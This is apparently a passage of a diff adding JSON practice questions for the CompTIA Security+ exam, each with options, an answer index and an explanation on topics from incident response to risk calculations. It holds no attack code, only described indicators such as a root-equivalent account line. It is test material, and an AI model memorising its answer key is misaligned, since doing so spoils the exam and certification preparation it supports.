+        "Shred each drive at a certified facility and keep the destruction certificate on record",
+        "Overwrite each drive once with zeros using an OS utility before the laptops are donated",
+        "Run the drive's built-in secure erase command, verify the result and record a certificate"
+      ],
+      "respuesta": 3,
+      "explicacion": "For reusable SSDs, the firmware secure erase or cryptographic erase function sanitizes all cells while keeping the drive working. Degaussing does not affect flash, shredding destroys the drive, and OS overwrites miss remapped blocks. Reference: CompTIA Security+ SY0-701 objective 4.2."
+    },
+    {
+      "pregunta": "Testers are hired to actively exploit systems, with permission, to find weaknesses. Which assessment is being performed?",
+      "opciones": [
+        "Penetration testing",
+        "A self-attestation",
+        "A vulnerability scan",
+        "A tabletop exercise"
+      ],
+      "respuesta": 0,
+      "explicacion": "Authorized active exploitation is penetration testing; a self-attestation is a declaration, a vulnerability scan identifies weaknesses without exploiting them and a tabletop exercise discusses a scenario. Reference: CompTIA Security+ SY0-701 objective 4.3."
+    },
+    {
+      "pregunta": "Which port does HTTPS use to carry encrypted web traffic?",
+      "opciones": [
+        "69",
+        "443",
+        "80",
+        "23"
+      ],
+      "respuesta": 1,
+      "explicacion": "HTTPS uses port 443; 80 is HTTP, 23 is Telnet, and 69 is TFTP. Reference: CompTIA Security+ SY0-701 objective 4.5."
+    },
+    {
+      "pregunta": "Extra monitoring is added because a critical flaw cannot be patched yet. Which response is in use?",
+      "opciones": [
+        "Full remediation",
+        "A penetration test",
+        "A compensating control",
+        "Risk avoidance"
+      ],
+      "respuesta": 2,
+      "explicacion": "A temporary substitute safeguard is a compensating control; the others stop the activity, fix it or test it. Reference: CompTIA Security+ SY0-701 objective 4.3."
+    },
+    {
+      "pregunta": "At an online gaming company, an attacker with admin rights on a web server cleared its local event logs, leaving investigators no record of the session. The company wants future records to survive a host compromise and to be correlated across its 300 servers. Which action BEST meets the requirement?",
+      "opciones": [
+        "Forward each server's logs in near real time to a central SIEM that correlates their events",
+        "Increase each server's local log size and retention period so older entries are kept longer",
+        "Turn on verbose debug logging on every server so each session leaves more detailed entries",
+        "Back up each server's log folder to a file share every night at the end of the business day"
+      ],
+      "respuesta": 0,
+      "explicacion": "Log aggregation into a SIEM moves events off the host as they occur and correlates them across systems. Bigger, more verbose or nightly-copied local logs can still be erased by an attacker with admin rights and do not correlate events. Reference: CompTIA Security+ SY0-701 objective 4.4."
+    },
+    {
+      "pregunta": "The proxy is configured to block sites by content category and reputation. Which control is being used?",
+      "opciones": [
+        "Web filtering",
+        "Disk encryption",
+        "Clustering",
+        "A web application firewall"
+      ],
+      "respuesta": 0,
+      "explicacion": "Blocking sites by category and reputation is web filtering; disk encryption protects stored data, clustering groups servers and a web application firewall protects a hosted web app. Reference: CompTIA Security+ SY0-701 objective 4.5."
+    },
+    {
+      "pregunta": "Which Windows mechanism centrally enforces security settings across all domain computers?",
+      "opciones": [
+        "A network access control server",
+        "Group Policy",
+        "A vulnerability scanner",
+        "A honeypot"
+      ],
+      "respuesta": 1,
+      "explicacion": "Central enforcement of domain settings is Group Policy; a network access control server admits devices by posture, a vulnerability scanner reports weaknesses and a honeypot lures attackers. Reference: CompTIA Security+ SY0-701 objective 4.5."
+    },
+    {
+      "pregunta": "A marketing agency's staff work from cafes and home on company laptops that do not use the corporate VPN. The agency needs to block connections to known malicious domains for every application on the laptop, wherever it connects. Which control BEST meets this requirement?",
+      "opciones": [
+        "An on-premises web proxy at head office that filters URLs by category and by reputation score",
+        "A cloud DNS filtering service enforced by an agent on each laptop that blocks malicious domains",
+        "A browser extension in Chrome and Edge that warns users before they open a malicious web page",
+        "An intrusion prevention system on the head office firewall that drops traffic to known bad hosts"
+      ],
+      "respuesta": 1,
+      "explicacion": "DNS filtering enforced on the endpoint applies to every application and follows the laptop to any network. Office-based proxies and IPS devices are not in the traffic path for off-network laptops, and a browser extension covers browsers alone. Reference: CompTIA Security+ SY0-701 objective 4.5."
+    },
+    {
+      "pregunta": "File integrity monitoring raises an alert at 03:12 on a Linux web server at a travel agency: /etc/passwd modified, new line svcbackup:x:0:0::/home/svcbackup:/bin/bash. There is no change ticket for the server this week. Which conclusion and response BEST fit the alert?",
+      "opciones": [
+        "A package update created a normal service account; close the alert as a false positive",
+        "A user changed their login shell to bash; log it as a low-priority configuration change",
+        "A new account with UID 0 was added without approval; treat it as a likely compromise",
+        "The FIM baseline is out of date; rebaseline the server to stop these repeated alerts"
+      ],
+      "respuesta": 2,
+      "explicacion": "A new /etc/passwd entry with UID 0 creates a second root-equivalent account, and without a change ticket it should be handled as a probable compromise. Treating it as a package account, a shell change or a stale baseline would dismiss a privileged backdoor. Reference: CompTIA Security+ SY0-701 objective 4.5."
+    },
+    {
+      "pregunta": "A receptionist at a dental clinic group cannot reach the patient system. The NAC log reads: host RECEP-07, machine certificate valid, posture FAIL: antivirus definitions 19 days old (policy maximum 3), action quarantine VLAN 999, remediation server reachable. What should the help desk do?",
+      "opciones": [
+        "Add RECEP-07's MAC address to the NAC bypass list so the receptionist can work right away",
+        "Have RECEP-07 update its antivirus definitions from the remediation server, then recheck",
+        "Reissue the machine certificate for RECEP-07, since its network authentication has failed",
+        "Move the switch port to the clinical VLAN by hand so the NAC decision is set aside today"
+      ],
+      "respuesta": 1,
+      "explicacion": "NAC quarantined the host because its antivirus definitions are out of date, and the remediation server is reachable from quarantine, so the fix is to update and re-run the posture check. Bypassing or overriding NAC admits a noncompliant device, and the certificate is not the problem. Reference: CompTIA Security+ SY0-701 objective 4.5."
+    },
+    {
+      "pregunta": "Clinicians at a research hospital may open a patient's record when they are assigned to that patient's ward, are on a rostered shift at that moment, and are connecting from a hospital-managed device. The checks must be evaluated at every request. Which access control model BEST fits?",
+      "opciones": [
+        "Role-based access control that grants record access to everyone in the Clinician role",
+        "Mandatory access control that compares a clinician's clearance with each record's label",
+        "Discretionary access control in which each patient record owner chooses who may open it",
+        "Attribute-based access control with a policy that evaluates ward, shift and device data"
+      ],
+      "respuesta": 3,
+      "explicacion": "Policies that combine user, resource and context attributes evaluated per request call for ABAC. RBAC grants by role alone, MAC by clearance labels, and DAC by owner choice, none of which handle time and device conditions. Reference: CompTIA Security+ SY0-701 objective 4.6."
+    },
+    {
+      "pregunta": "During a quarterly access review, an engineering firm finds 37 active VPN accounts belonging to staff who left during the past year. HR records leavers in its HR system, and IT disables accounts when a line manager emails a ticket. Which change BEST fixes the root cause?",
+      "opciones": [
+        "Link the HR system to the IAM platform so a recorded departure triggers account deprovisioning",
+        "Run the access review every month rather than every quarter so stale accounts are found sooner",
+        "Require MFA on all VPN logins so leavers with old passwords are unable to use their accounts",
+        "Set VPN accounts to expire after 90 days without a login so unused accounts are disabled later"
+      ],
+      "respuesta": 0,
+      "explicacion": "The stale accounts come from a manual hand-off between HR and IT, so the root fix is lifecycle automation that deprovisions when HR records a departure. Faster reviews, MFA and inactivity timers reduce symptoms but leave the process gap. Reference: CompTIA Security+ SY0-701 objective 4.6."
+    },
+    {
+      "pregunta": "Which automation drawback occurs when one orchestration platform's failure halts all dependent processes?",
+      "opciones": [
+        "Reduced reaction time",
+        "Enforced baselines",
+        "A workforce multiplier",
+        "A single point of failure"
+      ],
+      "respuesta": 3,
+      "explicacion": "One platform whose failure stops everything is a single point of failure; the others are benefits. Reference: CompTIA Security+ SY0-701 objective 4.7."
+    },
+    {
+      "pregunta": "Firewall logs show a finance workstation sent 18,000 DNS TXT queries in one hour to names such as a9f3k2v8q1z7m4.x7p2.update-cdn-sync.net, each with a different random label over 50 characters long. The domain was registered nine days ago. Which conclusion BEST fits the evidence?",
+      "opciones": [
+        "A misconfigured local resolver is retrying the same failed lookup for an internal hostname",
+        "The host is likely tunneling stolen data or C2 traffic out inside encoded DNS query names",
+        "A content delivery network is spreading software update traffic across many edge nodes",
+        "The workstation is the target of a DNS amplification attack from external open resolvers"
+      ],
+      "respuesta": 1,
+      "explicacion": "Thousands of unique, long, random labels in TXT queries to a newly registered domain indicate DNS tunneling for exfiltration or command and control. Resolver retries, CDN traffic and amplification attacks produce different patterns. Reference: CompTIA Security+ SY0-701 objective 4.9."
+    },
+    {
+      "pregunta": "The incident team at a parcel courier has isolated three infected depot hosts, blocked the attacker's C2 domain and finished forensic images of the disks. The malware and a scheduled task that relaunches it are still present on the hosts. Which step should the team take NEXT?",
+      "opciones": [
+        "Return the three hosts to production now and watch them closely with extra EDR monitoring",
+        "Hold the lessons-learned meeting to review what allowed the initial infection to happen",
+        "Remove the malware and its scheduled task, then reset the credentials used on the hosts",
+        "Disconnect the whole depot network from the WAN to make sure the attacker is contained"
+      ],
+      "respuesta": 2,
+      "explicacion": "After containment and evidence acquisition, the next phase is eradication: removing the malware, its persistence mechanism and compromised credentials. Recovery and lessons learned come later, and further containment is unnecessary once the hosts are isolated. Reference: CompTIA Security+ SY0-701 objective 4.8."
+    },
+    {
+      "pregunta": "A responder reaches a running Windows server at a credit union that is suspected of hosting a memory-resident backdoor. The server's logs are already forwarded to the SIEM, and nightly backups go to an offsite vault. Following the order of volatility, which evidence should be captured FIRST?",
+      "opciones": [
+        "A full bit-for-bit image of the server's system disk taken through a write blocker",
+        "An export of the server's event logs from the central SIEM platform for the period",
+        "Copies of the most recent nightly backup tapes held in the offsite storage vault",
+        "A capture of the server's RAM using a trusted memory acquisition tool on the host"
+      ],
+      "respuesta": 3,
+      "explicacion": "The order of volatility collects the most short-lived evidence first, and RAM holding a memory-resident backdoor is lost on shutdown. Disk images, centralized logs and offsite backups persist and can be collected afterwards. Reference: CompTIA Security+ SY0-701 objective 4.8."
+    },
+    {
+      "pregunta": "A platform that correlates endpoint, network and cloud telemetry for detection is deployed. Which solution is in use?",
+      "opciones": [
+        "A standalone signature-based antivirus scanner",
+        "A vulnerability scanner",
+        "A host-based firewall",
+        "Extended detection and response (XDR)"
+      ],
+      "respuesta": 3,
+      "explicacion": "Correlating telemetry across layers is XDR; a standalone antivirus scanner covers one layer, a vulnerability scanner lists weaknesses and a host-based firewall filters one machine. Reference: CompTIA Security+ SY0-701 objective 4.5."
+    },
+    {
+      "pregunta": "Which protocol standardizes how systems express and report their security configuration and vulnerability state?",
+      "opciones": [
+        "The Security Content Automation Protocol (SCAP)",
+        "The Address Resolution Protocol",
+        "The Spanning Tree Protocol",
+        "The Trivial File Transfer Protocol (TFTP)"
+      ],
+      "respuesta": 0,
+      "explicacion": "SCAP standardizes security configuration and vulnerability reporting; ARP, STP and TFTP serve address mapping, loop prevention and file transfer. Reference: CompTIA Security+ SY0-701 objective 4.4."
+    },
+    {
+      "pregunta": "Which document is the high-level plan for keeping critical operations running during a disruption?",
+      "opciones": [
+        "A penetration test report",
+        "A business continuity plan",
+        "An incident response plan",
+        "A change management policy"
+      ],
+      "respuesta": 1,
+      "explicacion": "Keeping operations running during disruption is the business continuity plan; a penetration test report records findings, an incident response plan handles security incidents and a change management policy governs approvals. Reference: CompTIA Security+ SY0-701 objective 5.1."
+    },
+    {
+      "pregunta": "At a pension administrator, a database administrator has built a new table of member contribution histories. She asks who should decide whether it is classified Confidential or Restricted and how long it is retained; she already runs its backups and encryption. Which role should make these decisions?",
+      "opciones": [
+        "The head of member services, as the data owner accountable for that business dataset",
+        "The database administrator herself, as the data custodian who operates the controls",
+        "The outsourced payroll bureau, as the data processor acting on the firm's instructions",
+        "The individual pension members, as the data subjects whose personal details are held"
+      ],
+      "respuesta": 0,
+      "explicacion": "The data owner is accountable for a dataset and decides its classification and retention, while the custodian applies the controls. Processors act on instructions and data subjects are the individuals described by the data. Reference: CompTIA Security+ SY0-701 objective 5.1."
+    },
+    {
+      "pregunta": "Valued at $2,000,000, a distribution warehouse sits in a flood zone. Engineers estimate that a flood would destroy 30% of its value, and such a flood is expected once every 20 years. What is the annualized loss expectancy (ALE) for flooding?",
+      "opciones": [
+        "$600,000 per year",
+        "$30,000 per year",
+        "$120,000 per year",
+        "$100,000 per year"
+      ],
+      "respuesta": 1,
+      "explicacion": "ALE = SLE x ARO, where SLE = asset value x exposure factor = 2,000,000 x 0.30 = 600,000 and ARO = 1/20 = 0.05, giving 30,000 a year. The other figures skip the ARO, misread it, or skip the exposure factor. Reference: CompTIA Security+ SY0-701 objective 5.2."
+    },
+    {
+      "pregunta": "Laptop thefts hit a courier firm eight times a year, with a single loss expectancy of $2,500 each. A tracking and remote-lock product costs $12,000 a year and is expected to cut thefts to two a year. Which statement BEST describes the cost justification?",
+      "opciones": [
+        "Not justified, because the $12,000 cost is higher than the $5,000 ALE left afterwards",
+        "Justified, because it removes the full $20,000 ALE and so saves the firm $8,000 a year",
+        "Justified, because it cuts ALE by $15,000, which is $3,000 more than its annual cost",
+        "Not justified, because its $12,000 annual cost exceeds the $2,500 single-loss figure"
+      ],
+      "respuesta": 2,
+      "explicacion": "A control is justified when the ALE reduction exceeds its annual cost: 20,000 before minus 5,000 after gives 15,000, which is 3,000 more than the 12,000 cost. The other statements compare against residual ALE, assume total elimination, or ignore frequency. Reference: CompTIA Security+ SY0-701 objective 5.2."
+    },
+    {
+      "pregunta": "Which risk posture describes an organization willing to take on more risk in pursuit of greater reward?",
+      "opciones": [
+        "Zero risk tolerance",
+        "An expansionary risk appetite",
+        "A conservative risk appetite",
+        "A neutral risk appetite"
+      ],
+      "respuesta": 1,
+      "explicacion": "Willingness to take more risk for reward is an expansionary appetite; the others are cautious or balanced. Reference: CompTIA Security+ SY0-701 objective 5.2."
+    },
+    {
+      "pregunta": "Product managers at a biotech startup plan a mobile app feature that would process customers' genetic data. The risk assessment shows possible regulatory fines far above the feature's projected revenue, no affordable control would bring the risk within the board's appetite, and no insurer will cover it. Which risk response is MOST appropriate?",
+      "opciones": [
+        "Transfer the risk by buying cyber insurance that covers regulatory fines for the feature",
+        "Accept the risk with a documented exception signed by the chief executive of the startup",
+        "Mitigate the risk by encrypting the genetic data at rest and in transit within the app",
+        "Avoid the risk by cancelling the launch so the app does not handle any genetic records"
+      ],
+      "respuesta": 3,
+      "explicacion": "With mitigation inadequate, no insurer available and the risk beyond appetite, avoidance by not launching the feature is the appropriate response. Transfer, acceptance and mitigation each fail one of the stated facts. Reference: CompTIA Security+ SY0-701 objective 5.2."
+    },
+    {
+      "pregunta": "Over the last year, a hospital pharmacy's dispensing server failed four times, with repair times of 2, 5, 3 and 6 hours. The business impact analysis sets a recovery time objective (RTO) of 4 hours for this system. Which statement BEST interprets these figures?",
+      "opciones": [
+        "MTTR is 16 hours, so repair is four times slower than the 4-hour RTO allows",
+        "MTTR is 4 hours, so every outage last year was recovered within the RTO",
+        "MTTR is 4 hours, yet two of the four outages ran past the RTO, so it needs work",
+        "MTBF is 4 hours, so the server fails too often for its 4-hour RTO to be met"
+      ],
+      "respuesta": 2,
+      "explicacion": "Mean time to repair is total repair time divided by failures: 16 / 4 = 4 hours. An average equal to the RTO still hides two repairs that exceeded it, so recovery capability needs improving; summing the repairs or confusing MTTR with MTBF misreads the data. Reference: CompTIA Security+ SY0-701 objective 5.2."
+    },
+    {
+      "pregunta": "Which impact metric is the average operating time between failures of a system?",
+      "opciones": [
+        "Mean time between failures (MTBF)",
+        "Mean time to repair (MTTR)",
+        "Recovery time objective (RTO)",
+        "Single-loss expectancy (SLE)"
+      ],
+      "respuesta": 0,
+      "explicacion": "Average uptime between failures is MTBF; MTTR is repair time, RTO is restore target, and SLE is single-event loss. Reference: CompTIA Security+ SY0-701 objective 5.2."
+    },
+    {
+      "pregunta": "Procurement at a mid-size bank is choosing a cloud payroll provider. The provider refuses customer on-site audits, but the bank's policy requires independent evidence that the provider's controls operated effectively over the past year. Which evidence BEST meets the policy?",
+      "opciones": [
+        "The provider's SOC 2 Type II report on control effectiveness across the last twelve months",
+        "The provider's SOC 2 Type I report describing its control design as at a single date",
+        "The bank's security questionnaire completed by the provider and signed as accurate",
+        "A right-to-audit clause plus an on-site inspection of the provider by the bank's team"
+      ],
+      "respuesta": 0,
+      "explicacion": "Independent evidence of operating effectiveness over a period is what a SOC 2 Type II report provides. Type I covers design at a point in time, questionnaires are self-attestation, and an on-site audit is ruled out by the provider. Reference: CompTIA Security+ SY0-701 objective 5.3."
+    },
+    {
+      "pregunta": "Which agreement is a formal but non-binding statement of intent between two parties?",
+      "opciones": [
+        "A business partners agreement (BPA)",
+        "A master service agreement (MSA)",
+        "A memorandum of understanding (MOU)",
+        "A service-level agreement"
+      ],
+      "respuesta": 2,
+      "explicacion": "A non-binding statement of intent is an MOU; a business partners agreement sets partner obligations, a master service agreement sets master terms and a service-level agreement sets service targets. Reference: CompTIA Security+ SY0-701 objective 5.3."
+    },
+    {
+      "pregunta": "An online retailer based in the EU confirms on Monday at 10:00 that an attacker exfiltrated 50,000 customer records containing names, emails and home addresses. The forensic investigation will take about three weeks. Under GDPR, which action BEST meets the compliance obligation?",
+      "opciones": [
+        "Wait until the forensic investigation finishes so the authority receives one complete report",
+        "Notify the supervisory authority within 72 hours with the facts known and add details later",
+        "Notify the payment card brands within 24 hours, since the attacker has taken customer data",
+        "Record the breach in the internal incident log and disclose it at the next annual audit cycle"
+      ],
+      "respuesta": 1,
+      "explicacion": "A personal data breach under GDPR must be reported to the supervisory authority within 72 hours of awareness, with details added as they emerge. Waiting for the full investigation or an annual audit misses the deadline, and card-brand notice does not apply to this data. Reference: CompTIA Security+ SY0-701 objective 5.4."
+    },
+    {
+      "pregunta": "Which privacy term refers to the individual whose personal data is being collected and processed?",
+      "opciones": [
+        "The data subject",
+        "The data processor",
+        "The data custodian",
+        "The data owner"
+      ],
+      "respuesta": 0,
+      "explicacion": "The individual whose data is processed is the data subject; the others process, safeguard and own the data. Reference: CompTIA Security+ SY0-701 objective 5.4."
+    },
+    {
+      "pregunta": "A flaw in a hotel group's self-service check-in kiosk app has an ALE of $6,000. Fixing it would cost $80,000 a year, insuring against it would cost $15,000 a year, and the kiosks support $400,000 of annual revenue. The residual risk is within the board's stated appetite. What should the risk committee do?",
+      "opciones": [
+        "Fund the $80,000 annual remediation so that the kiosk flaw is removed from the estate",
+        "Buy the $15,000 insurance policy so that any loss from the kiosk flaw is passed on",
+        "Formally accept the risk in the register with owner sign-off and a set review date",
+        "Withdraw the kiosks from service so that the flaw no longer exposes the hotel group"
+      ],
+      "respuesta": 2,
+      "explicacion": "When the expected loss is small, within appetite and cheaper than every treatment, formal risk acceptance with an owner and review date is appropriate. Remediation and insurance cost more than the ALE, and avoidance sacrifices far more revenue than the risk. Reference: CompTIA Security+ SY0-701 objective 5.2."
+    },
+    {
+      "pregunta": "An internal auditor at a property insurer reviews this excerpt from the HR file share log: user d.osei, 23:41 to 00:17, 214 files opened in /HR/Salaries, host WS-114 over a VPN session. HR confirms d.osei is a payroll clerk whose role includes the salary folder, working 08:00 to 16:00 with no overtime approved. Which audit finding BEST reflects this evidence?",
+      "opciones": [
+        "No finding, since the clerk's role grants access to the salary folder that was opened at night",
+        "An access design failure, since payroll clerks should hold no rights to salary files",
+        "An authentication failure, since the VPN admitted the clerk's account late at night",
+        "Anomalous use of legitimate access, outside approved hours, to escalate for review"
+      ],
+      "respuesta": 3,
+      "explicacion": "The log shows permitted access used in an unusual way: 214 files opened at night with no approved overtime, which should be reported as an anomaly and escalated. The rights are appropriate for the role and authentication worked, so neither is the finding, and ignoring it misses possible misuse or a compromised account. Reference: CompTIA Security+ SY0-701 objective 5.5."
+    },
+    {
+      "pregunta": "Testers hired by a regional retailer are bound by rules of engagement that forbid sending any traffic to, or contacting, the client's systems or staff before next week's start date. The testers want to begin mapping subdomains and employee names now. Which activity can they carry out without breaching the rules?",
+      "opciones": [
+        "Run a slow Nmap scan of the client's external address range to stay below IDS thresholds",
+        "Send a pretext email to a few staff asking them to confirm their job titles and teams",
+        "Request a DNS zone transfer from the client's own authoritative name servers",
+        "Search certificate transparency logs and public sites for subdomains and staff names"
+      ],
+      "respuesta": 3,
+      "explicacion": "Passive reconnaissance uses third-party and public sources without interacting with the target, so it fits rules that forbid contact. Scanning, emailing staff and zone transfers all interact with the client and are active. Reference: CompTIA Security+ SY0-701 objective 5.5."
+    },
+    {
+      "pregunta": "A manager must take the most appropriate first action when an employee reports anomalous account behavior. Which step fits?",
+      "opciones": [
+        "Report and escalate it for investigation",
+        "Tell the employee to ignore it unless it repeats",
+        "Delete the account without review",
+        "Wait to see if it recurs"
+      ],
+      "respuesta": 0,
+      "explicacion": "Reporting and escalating for investigation is the right first action; the others dismiss the signal or destroy evidence. Reference: CompTIA Security+ SY0-701 objective 5.6."
+    }
+  ]
+}
